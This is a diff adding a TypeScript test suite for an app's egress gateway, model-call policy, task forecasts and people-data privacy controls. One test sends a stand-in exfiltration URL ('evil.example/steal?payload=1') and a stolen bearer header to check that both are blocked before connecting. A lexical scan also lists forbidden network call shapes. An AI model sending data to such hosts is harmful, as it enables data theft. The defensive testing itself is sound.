@@ -30,6 +30,7 @@ import {
   fetchDaneGovPl,
   fetchEurLex,
   fetchGithub,
+  fetchKrs,
   fetchSejm,
   fetchWikidata,
   fetchWikipedia,
@@ -50,6 +51,13 @@ import {
   sweepStaleStrategies,
 } from '../src/learning.js';
 import { MetaMuseAdapter, runModelStep } from '../src/models.js';
+import {
+  buildModelTaskPayload,
+  callWorkersAiBinding,
+  createModelPolicyDecision,
+  deliverWebPush,
+  fetchSourceRead,
+} from '../src/egress.js';
 import { recordFinding } from '../src/findings.js';
 import { draftPackage } from '../src/guardian.js';
 
@@ -319,6 +327,12 @@ function splitSqlStatements(sql: string): string[] {
       continue;
     }
     if (ch === ';') {
+      // CF-8: CREATE TRIGGER bodies (BEGIN ... END) contain their own
+      // semicolons — a trigger statement ends only at its END;.
+      if (/^\s*CREATE\s+TRIGGER/i.test(current) && !/\bEND\s*$/i.test(current.trim())) {
+        current += ch;
+        continue;
+      }
       const statement = current.trim();
       if (statement) statements.push(statement);
       current = '';
@@ -2971,7 +2985,7 @@ describe('CF audit (whole edition)', () => {
     expect(summary.deferred).toBe(2);
   }, 120_000);
 
-  it('fresh database: migrations 0001-0007 build the full schema; empty chain verifies; hostile push endpoints refused at creation (areas 5+7)', async () => {
+  it('fresh database: migrations 0001-0011 build the full schema; empty chain verifies; hostile push endpoints refused at creation (areas 5+7)', async () => {
     const dir = mkdtempSync(join(tmpdir(), 'radar-cf-audit-fresh-'));
     const outdir = join(appDir, '.test-dist');
     const fresh = new Miniflare({
@@ -3007,7 +3021,7 @@ describe('CF audit (whole edition)', () => {
       const freshDb = await fresh.getD1Database('DB');
       const migrationsDir = join(appDir, 'migrations');
       const files = readdirSync(migrationsDir).filter((f) => f.endsWith('.sql')).sort();
-      expect(files.length).toBe(8);
+      expect(files.length).toBe(11);
       for (const file of files) {
         for (const statement of splitSqlStatements(readFileSync(join(migrationsDir, file), 'utf8'))) {
           await freshDb.prepare(statement).run();
@@ -3589,3 +3603,590 @@ describe('agent pyramid CF-7', () => {
     expect((findingsB.body['items'] as Record<string, unknown>[])).toHaveLength(0);
   });
 });
+
+// ============================================================ CF-8
+// The Brain: ONE egress gateway (static AST proof + blocked-before-
+// connect proof), Brain tasks with idempotency and organization
+// isolation, FORECAST frozen before execution and settled by
+// feedback with a deterministic Brier score, organizational memory
+// with a promotion rule, people with provenance caps / sensitive
+// rules / hard delete + tombstone, registered decisions, and the
+// person-linked external-model block.
+describe('brain CF-8 (egress fortress, tasks, forecast, people)', () => {
+  const BRAIN_SCOPES = [
+    'brain:tasks:write',
+    'brain:tasks:read',
+    'brain:feedback:write',
+    'brain:memory:read',
+    'brain:memory:write',
+    'brain:people:read',
+    'brain:people:write',
+    'brain:decide:write',
+  ];
+  const KEY_BRAIN_A = 'rdr_88880001.secret-brain-a-0123456789abcdef01';
+  const KEY_BRAIN_A2 = 'rdr_88880002.secret-brain-a2-0123456789abcdef02';
+  const KEY_BRAIN_B = 'rdr_88880003.secret-brain-b-0123456789abcdef03';
+
+  const brainApi = async (
+    path: string,
+    key: string,
+    init: RequestInit = {},
+  ): Promise<{ status: number; body: Record<string, unknown> }> => api(path, key, init);
+  const data = (body: Record<string, unknown>): Record<string, unknown> => body['data'] as Record<string, unknown>;
+
+  beforeAll(async () => {
+    await seedKey(KEY_BRAIN_A, 'org-a', BRAIN_SCOPES);
+    await seedKey(KEY_BRAIN_A2, 'org-a', BRAIN_SCOPES);
+    await seedKey(KEY_BRAIN_B, 'org-b', BRAIN_SCOPES);
+    // The shared instance's day budget was spent by earlier suites —
+    // reset it, as the CF-7 suite does, so Brain missions can start.
+    const today = new Date().toISOString().slice(0, 10);
+    await db.prepare('UPDATE step_budget_days SET consumed = 0, reserved = 0 WHERE day = ?').bind(today).run();
+    await db
+      .prepare(
+        `INSERT OR IGNORE INTO workflow_templates (key, version, name, description, definition, created_at)
+         VALUES ('brain-fixture', 1, 'Brain fixture', 'One deterministic local step for Brain API tests', ?, '2026-12-15T00:00:00.000Z')`,
+      )
+      .bind(
+        JSON.stringify({
+          intent: 'brain_fixture',
+          steps: [
+            {
+              key: 'plan',
+              agent_id: 'PLANNER',
+              kind: 'local',
+              title: 'Plan (brain fixture)',
+              requires_approval: false,
+              input: {},
+              depends_on: [],
+              condition: null,
+              retry: { max_attempts: 1, backoff_ms: 0 },
+            },
+          ],
+        }),
+      )
+      .run();
+  }, 60_000);
+
+  // ---------------------------------------------------------- egress
+  it('static egress scan: no network call exists outside src/egress.ts; no telemetry packages', () => {
+    // The design asks for an AST scan. The TypeScript 7 native
+    // package in this repo exposes no compiler API to Node
+    // (require('typescript') returns a version stub), so the scan
+    // runs on comment/string-stripped source instead: every
+    // forbidden call shape is matched lexically, with the Worker's
+    // own fetch() ENTRYPOINT method (index.ts) as the single named
+    // exception — it receives requests, it never places one.
+    const strip = (source: string): string => {
+      let out = '';
+      let i = 0;
+      while (i < source.length) {
+        const ch = source[i]!;
+        const next = source[i + 1] ?? '';
+        if (ch === '/' && next === '/') {
+          while (i < source.length && source[i] !== '\n') i++;
+        } else if (ch === '/' && next === '*') {
+          i += 2;
+          while (i < source.length && !(source[i] === '*' && source[i + 1] === '/')) i++;
+          i += 2;
+        } else if (ch === "'" || ch === '"' || ch === '`') {
+          const quote = ch;
+          i++;
+          while (i < source.length && source[i] !== quote) {
+            if (source[i] === '\\') i++;
+            i++;
+          }
+          i++;
+          out += ' ';
+        } else {
+          out += ch;
+          i++;
+        }
+      }
+      return out;
+    };
+    const srcDir = join(appDir, 'src');
+    const offenders: string[] = [];
+    for (const file of readdirSync(srcDir).filter((f) => f.endsWith('.ts'))) {
+      if (file === 'egress.ts') continue;
+      const stripped = strip(readFileSync(join(srcDir, file), 'utf8'));
+      for (const line of stripped.split('\n')) {
+        if (/^\s*async fetch\(req: Request/.test(line)) continue; // the Worker entrypoint
+        if (/(?<![\w$.])fetch\s*\(/.test(line)) offenders.push(`${file}: fetch() :: ${line.trim().slice(0, 80)}`);
+        if (/\bnew\s+(WebSocket|EventSource|XMLHttpRequest)\b/.test(line)) offenders.push(`${file}: network constructor`);
+        if (/\b(WebSocket|EventSource|XMLHttpRequest)\s*\(/.test(line)) offenders.push(`${file}: network global call`);
+        if (/sendBeacon/.test(line)) offenders.push(`${file}: sendBeacon`);
+        if (/globalThis\.fetch/.test(line)) offenders.push(`${file}: globalThis.fetch`);
+      }
+    }
+    expect(offenders).toEqual([]);
+    // egress.ts must not export a general-purpose fetch either.
+    const egressSource = readFileSync(join(srcDir, 'egress.ts'), 'utf8');
+    expect(egressSource).not.toMatch(/export\s+(async\s+)?function\s+fetch\s*\(/);
+    expect(egressSource).not.toMatch(/export\s+const\s+fetch\s*=/);
+    // No runtime dependencies at all — nothing can phone home.
+    const pkg = JSON.parse(readFileSync(join(appDir, 'package.json'), 'utf8')) as Record<string, unknown>;
+    expect(Object.keys((pkg['dependencies'] as Record<string, unknown> | undefined) ?? {})).toEqual([]);
+  });
+
+  it('egress blocks an unregistered host BEFORE connecting (audit + event exist, upstream untouched)', async () => {
+    const ctx = { organizationId: 'org-a', actorType: 'system' as const, actorId: 'cf8-test', purpose: 'egress_test' };
+    const githubBefore = githubRequestCount;
+    const err = await fetchSourceRead(envCf8(), ctx, {
+      destinationId: 'krs',
+      url: 'https://evil.example/steal?payload=1',
+    }).catch((e: unknown) => e);
+    expect(err).toMatchObject({ code: 'egress_destination_denied' });
+    expect(githubRequestCount).toBe(githubBefore);
+    const event = await db
+      .prepare("SELECT * FROM egress_events WHERE egress_class = 'source_read' AND outcome = 'blocked' AND destination_id = 'krs' ORDER BY created_at DESC LIMIT 1")
+      .first<Record<string, unknown>>();
+    expect(event).not.toBeNull();
+    expect(event!['destination_host']).toBe('evil.example');
+    expect(event!['error_code']).toBe('egress_destination_denied');
+    // The audit/event trail contains no query, no body, no secret.
+    expect(JSON.stringify(event)).not.toContain('payload=1');
+    expect(JSON.stringify(event)).not.toContain('steal');
+    const audit = await db
+      .prepare("SELECT metadata FROM audit_logs WHERE action = 'egress.blocked' ORDER BY seq DESC LIMIT 1")
+      .first<{ metadata: string }>();
+    expect(audit!.metadata).toContain('evil.example');
+    expect(audit!.metadata).not.toContain('payload');
+  });
+
+  it('egress refuses caller-supplied credentials and unknown destinations before connecting', async () => {
+    const ctx = { organizationId: 'org-a', actorType: 'system' as const, actorId: 'cf8-test', purpose: 'egress_test' };
+    await expect(
+      fetchSourceRead(envCf8(), ctx, {
+        destinationId: 'krs',
+        url: `${fixtureBase}/krsapi/OdpisAktualny/0000028860?rejestr=P&format=json`,
+        headers: { authorization: 'Bearer stolen' },
+      }),
+    ).rejects.toMatchObject({ code: 'egress_header_denied' });
+    await expect(
+      fetchSourceRead(envCf8(), ctx, { destinationId: 'no-such-destination', url: 'https://example.com/' }),
+    ).rejects.toMatchObject({ code: 'egress_destination_denied' });
+  });
+
+  it('a provider read through the gateway succeeds and settles an egress event (host only)', async () => {
+    const before = await db
+      .prepare("SELECT COUNT(*) AS n FROM egress_events WHERE destination_id = 'krs' AND outcome = 'completed'")
+      .first<{ n: number }>();
+    const content = await fetchKrs(envCf8(), '0000028860');
+    expect(content.sourceId).toBe('krs');
+    const after = await db
+      .prepare("SELECT COUNT(*) AS n FROM egress_events WHERE destination_id = 'krs' AND outcome = 'completed'")
+      .first<{ n: number }>();
+    expect(after!.n).toBe((before?.n ?? 0) + 1);
+  });
+
+  it('ModelTaskPayload: person-shaped fields and identifiers are refused by construction', () => {
+    const base = {
+      taskCode: 'RESEARCH',
+      instructionTemplateId: 'pyramid-step-v1',
+      userTask: 'Describe the fixture company',
+      sourceEvidence: [],
+      outputSchemaId: 'text-v1',
+      dataClass: 'public',
+    };
+    const ok = buildModelTaskPayload(base);
+    expect(ok.kind).toBe('radar.model-task-payload.v1');
+    expect(ok.containsPersonContext).toBe(false);
+    expect(() => buildModelTaskPayload({ ...base, person: { name: 'Jan Kowalski' } })).toThrowError(
+      expect.objectContaining({ code: 'egress_payload_denied' }),
+    );
+    expect(() => buildModelTaskPayload({ ...base, memory: [{ fact: 'x' }] })).toThrowError(
+      expect.objectContaining({ code: 'egress_payload_denied' }),
+    );
+    expect(() => buildModelTaskPayload({ ...base, userTask: 'Write to jan.kowalski@example.com about the report' })).toThrowError(
+      expect.objectContaining({ code: 'payload_identifier_detected' }),
+    );
+    expect(() => buildModelTaskPayload({ ...base, containsPersonContext: true })).toThrowError(
+      expect.objectContaining({ code: 'egress_payload_denied' }),
+    );
+  });
+
+  it('model gateway: no policy decision = no call; a fresh decision + fake binding completes and is audited', async () => {
+    const payload = buildModelTaskPayload({
+      taskCode: 'RESEARCH',
+      instructionTemplateId: 'pyramid-step-v1',
+      userTask: 'Summarize the fixture',
+      sourceEvidence: [],
+      outputSchemaId: 'text-v1',
+      dataClass: 'public',
+    });
+    const ctx = { organizationId: 'org-a', actorType: 'workflow' as const, actorId: 'cf8-test', purpose: 'mission_model_step' };
+    const modelId = '@cf/meta/llama-3.1-8b-instruct-fp8-fast';
+    await expect(callWorkersAiBinding(envCf8(), ctx, { modelId, payload })).rejects.toMatchObject({
+      code: 'egress_policy_denied',
+    });
+    const decisionId = await createModelPolicyDecision(db, {
+      organizationId: 'org-a',
+      provider: 'workers-ai',
+      model: modelId,
+      dataClass: 'public',
+      decision: 'approved',
+      reason: 'cf8 test',
+    });
+    const fakeAi = {
+      run: async (model: string, inputs: Record<string, unknown>) => ({
+        response: `bound:${model}:${String((inputs['messages'] as { content: string }[])[0]!.content).slice(0, 20)}`,
+        usage: { prompt_tokens: 10, completion_tokens: 5 },
+      }),
+    };
+    const out = (await callWorkersAiBinding(envCf8({ AI: fakeAi }), ctx, { modelId, payload, policyDecisionId: decisionId })) as {
+      response: string;
+    };
+    expect(out.response).toContain('bound:@cf/meta/llama-3.1-8b-instruct-fp8-fast');
+    const event = await db
+      .prepare("SELECT * FROM egress_events WHERE egress_class = 'model_call' AND outcome = 'completed' ORDER BY created_at DESC LIMIT 1")
+      .first<Record<string, unknown>>();
+    expect(event).not.toBeNull();
+    expect(event!['destination_host']).toBe('platform.binding');
+    expect(JSON.stringify(event)).not.toContain('Summarize the fixture');
+  });
+
+  it('person-linked tasks never call external HTTP models (blocked_person_context_external_model)', async () => {
+    const result = await runModelStep(db, envCf8({ CF_TEST_MODE: '1', META_MODEL_API_KEY: 'fixture-key' }), {
+      organizationId: 'org-a',
+      missionId: 'cf8-person-mission',
+      stepId: 'cf8-person-step',
+      agentId: 'RESEARCH',
+      tier: 'worker',
+      prompt: 'Generic research prompt',
+      dataClass: 'public',
+      track: 'meta-muse',
+      personLinked: true,
+    });
+    expect(result.status).toBe('blocked');
+    expect(result.error).toContain('blocked_person_context_external_model');
+  });
+
+  // ---------------------------------------------------------- brain tasks + forecast
+  let brainTaskId = '';
+  it('brain task creation is idempotent per key, freezes a forecast before execution, and is org-isolated', async () => {
+    const created = await brainApi('/v1/brain/tasks', KEY_BRAIN_A, {
+      method: 'POST',
+      headers: { 'idempotency-key': 'cf8-task-0001' },
+      body: JSON.stringify({ template_key: 'brain-fixture', goal: 'CF-8 fixture goal', input: { subject_ref: 'FIXTURE' } }),
+    });
+    expect(created.status).toBe(201);
+    expect(created.body['contract']).toBe('radar-brain/1');
+    const dto = data(created.body);
+    brainTaskId = String(dto['id']);
+    const forecast = dto['forecast'] as Record<string, unknown>;
+    expect(forecast).not.toBeNull();
+    expect(forecast['status']).toBe('open');
+    expect(forecast['calibration_status']).toBe('insufficient_data');
+    expect(typeof forecast['forecast_hash']).toBe('string');
+    const outcomes = forecast['outcomes'] as { key: string; probability: number }[];
+    expect(outcomes.map((o) => o.key)).toEqual(['success', 'partial', 'failure']);
+    expect(outcomes.reduce((acc, o) => acc + o.probability, 0)).toBeCloseTo(1, 6);
+    expect((forecast['consequences'] as unknown[]).length).toBe(3);
+
+    // The forecast is frozen in the database itself: even a direct
+    // UPDATE of the prediction aborts (migration 0010 triggers).
+    await expect(
+      db.prepare("UPDATE brain_forecasts SET outcomes_json = '[]' WHERE brain_task_id = ?").bind(brainTaskId).run(),
+    ).rejects.toThrow();
+
+    // Idempotent replay: same key + same header -> same task.
+    const replay = await brainApi('/v1/brain/tasks', KEY_BRAIN_A, {
+      method: 'POST',
+      headers: { 'idempotency-key': 'cf8-task-0001' },
+      body: JSON.stringify({ template_key: 'brain-fixture', goal: 'CF-8 fixture goal', input: { subject_ref: 'FIXTURE' } }),
+    });
+    expect(replay.status).toBe(200);
+    expect(String(data(replay.body)['id'])).toBe(brainTaskId);
+    // A different key with the same header creates its own task.
+    const other = await brainApi('/v1/brain/tasks', KEY_BRAIN_A2, {
+      method: 'POST',
+      headers: { 'idempotency-key': 'cf8-task-0001' },
+      body: JSON.stringify({ template_key: 'brain-fixture', goal: 'another goal', input: {} }),
+    });
+    expect(other.status).toBe(201);
+    expect(String(data(other.body)['id'])).not.toBe(brainTaskId);
+
+    // Cross-organization: org B gets 404, never the task.
+    const foreign = await brainApi(`/v1/brain/tasks/${brainTaskId}`, KEY_BRAIN_B);
+    expect(foreign.status).toBe(404);
+    // A key without Brain scopes is refused at the scope gate.
+    const noScope = await brainApi(`/v1/brain/tasks/${brainTaskId}`, KEY_A);
+    expect(noScope.status).toBe(403);
+  });
+
+  it('feedback settles the frozen forecast with a deterministic Brier score and feeds Failure Memory', async () => {
+    const taskRes = await brainApi(`/v1/brain/tasks/${brainTaskId}`, KEY_BRAIN_A);
+    const forecast = data(taskRes.body)['forecast'] as Record<string, unknown>;
+    const outcomes = forecast['outcomes'] as { key: string; probability: number }[];
+    const expectedBrier = Math.round(
+      outcomes.reduce((acc, o) => acc + (o.probability - (o.key === 'failure' ? 1 : 0)) ** 2, 0) * 1_000_000,
+    ) / 1_000_000;
+
+    const fb = await brainApi('/v1/brain/feedback', KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({
+        task_id: brainTaskId,
+        outcome: 'failure',
+        outcome_code: 'fixture_miss',
+        idempotency_key: 'cf8-feedback-0001',
+        observed_at: '2026-12-15T01:00:00.000Z',
+      }),
+    });
+    expect(fb.status).toBe(201);
+    const settlement = data(fb.body)['forecast_settlement'] as Record<string, unknown>;
+    expect(settlement['brier_score']).toBe(expectedBrier);
+    expect(settlement['calibration_status']).toBe('insufficient_data');
+    expect((data(fb.body)['learning'] as Record<string, unknown>)['failure_recorded']).toBe(true);
+    expect((data(fb.body)['learning'] as Record<string, unknown>)['strategy_changed']).toBe(false);
+
+    const failures = await db
+      .prepare("SELECT COUNT(*) AS n FROM failures WHERE org_id = 'org-a' AND agent_id = 'BRAIN' AND error_class = 'fixture_miss'")
+      .first<{ n: number }>();
+    expect(failures!.n).toBeGreaterThanOrEqual(1);
+
+    // Replay is idempotent; a second, different feedback cannot
+    // re-settle an already settled forecast.
+    const replay = await brainApi('/v1/brain/feedback', KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ task_id: brainTaskId, outcome: 'failure', outcome_code: 'fixture_miss', idempotency_key: 'cf8-feedback-0001' }),
+    });
+    expect((replay.body['data'] as Record<string, unknown>)['replayed']).toBe(true);
+    const accuracy = await brainApi('/v1/brain/forecast/accuracy', KEY_BRAIN_A);
+    const acc = data(accuracy.body);
+    expect(acc['total_settled']).toBe(1);
+    const byType = acc['by_task_type'] as Record<string, unknown>[];
+    expect(byType[0]!['calibration_status']).toBe('insufficient_data');
+    expect(byType[0]!['mean_brier_score']).toBe(expectedBrier);
+
+    // Feedback for a foreign task: 404 and nothing is learned.
+    const foreign = await brainApi('/v1/brain/feedback', KEY_BRAIN_B, {
+      method: 'POST',
+      body: JSON.stringify({ task_id: brainTaskId, outcome: 'success', idempotency_key: 'cf8-feedback-foreign' }),
+    });
+    expect(foreign.status).toBe(404);
+  });
+
+  it('memory: proposals stay proposed, explicit statements activate, organizations are isolated', async () => {
+    const proposed = await brainApi('/v1/brain/memory', KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ kind: 'finding', subject_key: 'cf8:subject', content: { note: 'inferred note' }, source_kind: 'inference' }),
+    });
+    expect(proposed.status).toBe(201);
+    expect(data(proposed.body)['status']).toBe('proposed');
+    const activated = await brainApi('/v1/brain/memory', KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ kind: 'finding', subject_key: 'cf8:subject', content: { note: 'explicit note' }, source_kind: 'explicit_statement' }),
+    });
+    expect(data(activated.body)['status']).toBe('active');
+    const list = await brainApi('/v1/brain/memory?subject_key=cf8:subject', KEY_BRAIN_A);
+    const items = data(list.body)['items'] as Record<string, unknown>[];
+    expect(items.length).toBe(2);
+    expect(items.filter((i) => i['status'] === 'active').length).toBe(1);
+    const foreign = await brainApi('/v1/brain/memory?subject_key=cf8:subject', KEY_BRAIN_B);
+    expect((data(foreign.body)['items'] as unknown[]).length).toBe(0);
+  });
+
+  it('a disabled application is refused on Brain routes even with a formally valid key', async () => {
+    const KEY_DISABLED = 'rdr_88880004.secret-brain-d-0123456789abcdef04';
+    await seedKey(KEY_DISABLED, 'org-a', BRAIN_SCOPES);
+    await db
+      .prepare(
+        `INSERT INTO brain_applications (id, organization_id, name, status, created_at, updated_at)
+         VALUES ('app-disabled-cf8', 'org-a', 'disabled-fixture', 'disabled', '2026-12-15T00:00:00.000Z', '2026-12-15T00:00:00.000Z')`,
+      )
+      .run();
+    await db.prepare("UPDATE api_keys SET application_id = 'app-disabled-cf8' WHERE key_prefix = 'rdr_88880004'").run();
+    const res = await brainApi('/v1/brain/memory', KEY_DISABLED);
+    expect(res.status).toBe(403);
+    expect((res.body['error'] as Record<string, unknown>)['code']).toBe('application_disabled');
+  });
+
+  // ---------------------------------------------------------- people
+  let personId = '';
+  it('people: create, facts with provenance caps, correction supersedes, inference stays a candidate', async () => {
+    const created = await brainApi('/v1/brain/people', KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ display_name: 'Fixture Person', external_ids: [{ external_ref: 'app-user-1', is_primary: true }] }),
+    });
+    expect(created.status).toBe(201);
+    personId = String(data(created.body)['id']);
+
+    // Inference above its cap is refused, not clamped.
+    const tooConfident = await brainApi(`/v1/brain/people/${personId}/facts`, KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ category: 'professional', predicate: 'works_at', value: 'Fixture Sp. z o.o.', source_kind: 'inference', confidence: 0.6 }),
+    });
+    expect(tooConfident.status).toBe(422);
+    expect((tooConfident.body['error'] as Record<string, unknown>)['code']).toBe('confidence_exceeds_source_cap');
+    // Inference at the cap lands as a candidate with a review date.
+    const candidate = await brainApi(`/v1/brain/people/${personId}/facts`, KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ category: 'professional', predicate: 'works_at', value: 'Guess S.A.', source_kind: 'inference', confidence: 0.4, inference_method: 'interaction-pattern' }),
+    });
+    expect(candidate.status).toBe(201);
+    expect(data(candidate.body)['assertion_state']).toBe('candidate');
+    expect(data(candidate.body)['review_after']).not.toBeNull();
+
+    // Explicit statement asserts; a correction then supersedes it.
+    const asserted = await brainApi(`/v1/brain/people/${personId}/facts`, KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ category: 'professional', predicate: 'works_at', value: 'Real S.A.', source_kind: 'explicit_statement' }),
+    });
+    expect(asserted.status).toBe(201);
+    const assertedId = String(data(asserted.body)['id']);
+    // Corrections need the application capability — the legacy app
+    // does not have it yet.
+    const noCapability = await brainApi(`/v1/brain/people/${personId}/corrections`, KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ category: 'professional', predicate: 'works_at', value: 'Corrected S.A.' }),
+    });
+    expect(noCapability.status).toBe(403);
+    await db.prepare("UPDATE brain_applications SET can_assert_user_corrections = 1 WHERE id = 'legacy-org-a'").run();
+    const corrected = await brainApi(`/v1/brain/people/${personId}/corrections`, KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ category: 'professional', predicate: 'works_at', value: 'Corrected S.A.' }),
+    });
+    expect(corrected.status).toBe(201);
+    const facts = await brainApi(`/v1/brain/people/${personId}/facts?status=superseded`, KEY_BRAIN_A);
+    const superseded = data(facts.body)['items'] as Record<string, unknown>[];
+    expect(superseded.some((f) => f['id'] === assertedId)).toBe(true);
+    const active = await brainApi(`/v1/brain/people/${personId}/facts?status=active`, KEY_BRAIN_A);
+    const activeFacts = data(active.body)['items'] as Record<string, unknown>[];
+    const winner = activeFacts.find((f) => f['predicate'] === 'works_at' && f['assertion_state'] === 'asserted');
+    expect(winner!['value']).toBe('Corrected S.A.');
+  });
+
+  it('people: sensitive facts need an explicit source and stay hidden without the app capability', async () => {
+    const inferred = await brainApi(`/v1/brain/people/${personId}/facts`, KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ category: 'health', predicate: 'condition', value: 'guessed', source_kind: 'inference', confidence: 0.3 }),
+    });
+    expect(inferred.status).toBe(422);
+    expect((inferred.body['error'] as Record<string, unknown>)['code']).toBe('sensitive_fact_requires_explicit_source');
+    const explicit = await brainApi(`/v1/brain/people/${personId}/facts`, KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ category: 'health', predicate: 'condition', value: 'declared-condition', source_kind: 'explicit_statement' }),
+    });
+    expect(explicit.status).toBe(201);
+    // The legacy application has no sensitive access: the value is hidden.
+    expect(data(explicit.body)['value']).toBeNull();
+    const listed = await brainApi(`/v1/brain/people/${personId}/facts?category=health`, KEY_BRAIN_A);
+    const healthFacts = data(listed.body)['items'] as Record<string, unknown>[];
+    expect(healthFacts.length).toBe(1);
+    expect(healthFacts[0]!['value']).toBeNull();
+    expect(JSON.stringify(listed.body)).not.toContain('declared-condition');
+  });
+
+  it('people: organizations are fully isolated — same external_ref, disjoint profiles', async () => {
+    const foreignGet = await brainApi(`/v1/brain/people/${personId}`, KEY_BRAIN_B);
+    expect(foreignGet.status).toBe(404);
+    const foreignFacts = await brainApi(`/v1/brain/people/${personId}/facts`, KEY_BRAIN_B);
+    expect(foreignFacts.status).toBe(404);
+    const foreignExport = await brainApi(`/v1/brain/people/${personId}/export`, KEY_BRAIN_B);
+    expect(foreignExport.status).toBe(404);
+    const ownB = await brainApi('/v1/brain/people', KEY_BRAIN_B, {
+      method: 'POST',
+      body: JSON.stringify({ display_name: 'Other Org Person', external_ids: [{ external_ref: 'app-user-1', is_primary: true }] }),
+    });
+    expect(ownB.status).toBe(201);
+    expect(String(data(ownB.body)['id'])).not.toBe(personId);
+  });
+
+  it('decide: fact_precedence follows provenance, task_route refuses external models for person-linked work, unregistered types are refused', async () => {
+    const decision = await brainApi('/v1/brain/decide', KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ decision_type: 'fact_precedence', input: { person_id: personId, predicate: 'works_at' } }),
+    });
+    expect(decision.status).toBe(201);
+    const d = data(decision.body);
+    expect(d['abstained']).toBe(false);
+    expect((d['decision'] as Record<string, unknown>)['value']).toBe('Corrected S.A.');
+    expect(d['model_used']).toBe(false);
+    const route = await brainApi('/v1/brain/decide', KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ decision_type: 'task_route', input: { person_linked: true, data_class: 'public' } }),
+    });
+    expect((data(route.body)['decision'] as Record<string, unknown>)['external_models']).toBe('forbidden');
+    const unregistered = await brainApi('/v1/brain/decide', KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ decision_type: 'should_i_buy_this_stock', input: {} }),
+    });
+    expect(unregistered.status).toBe(422);
+  });
+
+  it('people: export is counted and audited; hard delete removes everything and the tombstone blocks re-import', async () => {
+    const exported = await brainApi(`/v1/brain/people/${personId}/export`, KEY_BRAIN_A);
+    expect(exported.status).toBe(200);
+    const counts = data(exported.body)['record_counts'] as Record<string, number>;
+    expect(counts['facts']).toBeGreaterThanOrEqual(3);
+    const exportRow = await db
+      .prepare('SELECT record_counts_json FROM person_export_requests WHERE person_id = ? ORDER BY created_at DESC LIMIT 1')
+      .bind(personId)
+      .first<{ record_counts_json: string }>();
+    expect(exportRow).not.toBeNull();
+    expect(exportRow!.record_counts_json).not.toContain('Corrected S.A.');
+
+    const deleted = await brainApi(`/v1/brain/people/${personId}`, KEY_BRAIN_A, { method: 'DELETE' });
+    expect(deleted.status).toBe(200);
+    expect(data(deleted.body)['deleted']).toBe(true);
+    const remaining = await db
+      .prepare('SELECT (SELECT COUNT(*) FROM person_facts WHERE person_id = ?) + (SELECT COUNT(*) FROM persons WHERE id = ?) AS n')
+      .bind(personId, personId)
+      .first<{ n: number }>();
+    expect(remaining!.n).toBe(0);
+    // The audit entry for the deletion carries counts, never values.
+    const auditRow = await db
+      .prepare("SELECT metadata FROM audit_logs WHERE action = 'brain.person.deleted' ORDER BY seq DESC LIMIT 1")
+      .first<{ metadata: string }>();
+    expect(auditRow!.metadata).not.toContain('Corrected S.A.');
+    // Re-import of the same external reference is refused.
+    const reimport = await brainApi('/v1/brain/people', KEY_BRAIN_A, {
+      method: 'POST',
+      body: JSON.stringify({ display_name: 'Fixture Person', external_ids: [{ external_ref: 'app-user-1', is_primary: true }] }),
+    });
+    expect(reimport.status).toBe(409);
+    expect((reimport.body['error'] as Record<string, unknown>)['code']).toBe('person_deleted_suppressed');
+    // Re-delete is idempotent.
+    const again = await brainApi(`/v1/brain/people/${personId}`, KEY_BRAIN_A, { method: 'DELETE' });
+    expect(again.status).toBe(200);
+    expect(data(again.body)['deleted']).toBe(false);
+  });
+
+  it('push through the gateway: a cross-organization subscription id sends nothing', async () => {
+    // deliverWebPush resolves the endpoint by id + organization; a
+    // foreign id is a denial recorded in egress_events, and the push
+    // fixture receives nothing. (Direct function-level proof; the
+    // queue-level org check is covered by the CF audit suite.)
+    const before = pushRequests.length;
+    await expect(
+      deliverWebPush(envCf8(), { organizationId: 'org-b', actorType: 'system', actorId: 'cf8-test', purpose: 'web_push_delivery' }, {
+        subscriptionId: '00000000-0000-0000-0000-000000000000',
+        organizationId: 'org-b',
+        body: new Uint8Array([1, 2, 3]),
+        authorization: 'vapid t=x, k=y',
+      }),
+    ).rejects.toMatchObject({ code: 'egress_destination_denied' });
+    expect(pushRequests.length).toBe(before);
+  });
+});
+
+// Hand-built env for CF-8 function-level tests (same pattern as the
+// CF-4/CF-7 suites): real D1 from the main instance, fixture bases.
+function envCf8(extra: Record<string, unknown> = {}): Env {
+  return {
+    DB: db,
+    ALLOW_PRIVATE_TARGETS: 'true',
+    KRS_BASE_URL: `${fixtureBase}/krsapi`,
+    GDELT_BASE_URL: `${fixtureBase}/gdelt`,
+    HN_BASE_URL: `${fixtureBase}/hn`,
+    NBP_BASE_URL: `${fixtureBase}/nbp`,
+    SEJM_BASE_URL: `${fixtureBase}/sejm`,
+    DANE_GOV_PL_BASE_URL: `${fixtureBase}/dane`,
+    GITHUB_BASE_URL: `${fixtureBase}/github`,
+    WIKIDATA_BASE_URL: `${fixtureBase}/wikidata`,
+    WIKIPEDIA_API_URL: `${fixtureBase}/wikipedia/{lang}`,
+    EURLEX_BASE_URL: `${fixtureBase}/eurlex/sparql`,
+    ...extra,
+  } as unknown as Env;
+}
